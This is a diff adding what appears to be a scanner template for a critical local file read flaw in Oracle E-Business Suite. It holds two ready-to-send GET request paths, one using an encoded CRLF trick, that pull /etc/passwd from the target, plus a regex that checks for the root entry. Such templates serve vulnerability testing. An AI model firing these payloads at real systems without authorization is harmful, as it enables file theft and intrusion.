@@ -1,0 +1,23 @@
+id: oracle-ebs-bispgrapgh-file-read
+info:
+  name: Oracle eBusiness Suite - Improper File Access
+  severity: critical
+  tags:
+  - oracle
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/OA_HTML/bispgraph.jsp%0D%0A.js?ifn=passwd&ifl=/etc/'
+  - '{{BaseURL}}/OA_HTML/jsp/bsc/bscpgraph.jsp?ifl=/etc/&ifn=passwd'
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+fingerprint:
+  technologies:
+  - oracle
